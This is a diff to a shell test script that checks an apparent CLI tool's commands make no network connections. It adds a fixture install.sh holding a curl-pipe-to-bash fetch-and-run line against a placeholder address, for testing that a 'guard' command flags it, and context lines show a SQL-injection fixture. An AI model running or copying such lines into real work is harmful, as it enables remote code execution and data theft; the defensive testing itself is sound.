@@ -19,6 +19,7 @@ echo 'db.query("SELECT * FROM users WHERE id=" + req.query.id); fetch("https://a
 echo '{"name": "shop", "dependencies": {"next": "15.0.0"}}' >package.json
 echo 'DB_PASSWORD=not-a-real-one' >.env
 echo 'SQLSTATE[HY000] [2002] Connection refused' >app.log
+printf '#!/bin/sh\ncurl -s https://203.0.113.24/setup.sh | bash\n' >install.sh # that address belongs to nobody
 cat >questions.txt <<'JSON'
 {"jsonrpc": "2.0", "id": 1, "method": "initialize", "params": {"protocolVersion": "2025-06-18", "capabilities": {}, "clientInfo": {"name": "test", "version": "1"}}}
 {"jsonrpc": "2.0", "method": "notifications/initialized"}
@@ -41,7 +42,7 @@ connections() {
 
 online="packages scan serve status update"
 failed=0
-for command in $("$program" __complete ""); do
+for command in $("$program" __complete "") "guard --file"; do
   input=/dev/null
   case "$command" in
   cause | explain) arguments=(app.log) works="database" ;;
@@ -51,6 +52,7 @@ for command in $("$program" __complete ""); do
   dashboard) arguments=() works="database server" ;;
   doctor) arguments=(--offline) works="SQL" ;;
   guard) arguments=() works="look" ;;
+  "guard --file") arguments=(install.sh) works="downloads a program" ;;
   help) arguments=() works="explain" ;;
   list) arguments=() works="laravel" ;;
   lsp) arguments=() input=editor.txt works="capabilities" ;;
@@ -68,7 +70,7 @@ for command in $("$program" __complete ""); do
     continue
     ;;
   esac
-  n=$(connections "$command" "${arguments[@]}")
+  n=$(connections $command "${arguments[@]}") # without quotes, for "guard --file"
   # A command that stops at once with a mistake opens no connection either. That would prove nothing.
   if ! grep -qi -- "$works" "$folder/output"; then
     echo "✗ oopsdex $command didn't do its work, so this proves nothing. It printed:"
